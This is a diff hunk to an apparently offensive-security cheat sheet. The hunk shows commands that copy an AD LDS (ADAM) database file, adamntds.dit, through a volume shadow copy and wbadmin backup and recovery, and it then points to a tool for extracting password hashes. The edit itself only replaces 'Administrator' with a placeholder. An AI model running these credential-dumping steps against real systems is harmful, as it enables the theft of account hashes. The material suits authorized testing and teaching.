@@ -151,7 +151,7 @@ cp "\\?\GLOBALROOT\Device\HarddiskVolumeShadowCopyX\Program files\Microsoft ADAM
 
 ```ps1
 wbadmin.exe start backup -backupTarget:e: -vssCopy -include:"C:\Program Files\Microsoft ADAM\instance1\data\adamntds.dit"
-wbadmin.exe start recovery -version:08/04/2023-12:59 -items:"c:\Program Files\Microsoft ADAM\instance1\data\adamntds.dit" -itemType:File -recoveryTarget:C:\Users\Administrator\Desktop\ -backupTarget:e:
+wbadmin.exe start recovery -version:08/04/2023-12:59 -items:"c:\Program Files\Microsoft ADAM\instance1\data\adamntds.dit" -itemType:File -recoveryTarget:C:\Users\<USER>\Desktop\ -backupTarget:e:
 ```
 
 - Extract hashes with [synacktiv/ntdissector](https://github.com/synacktiv/ntdissector)
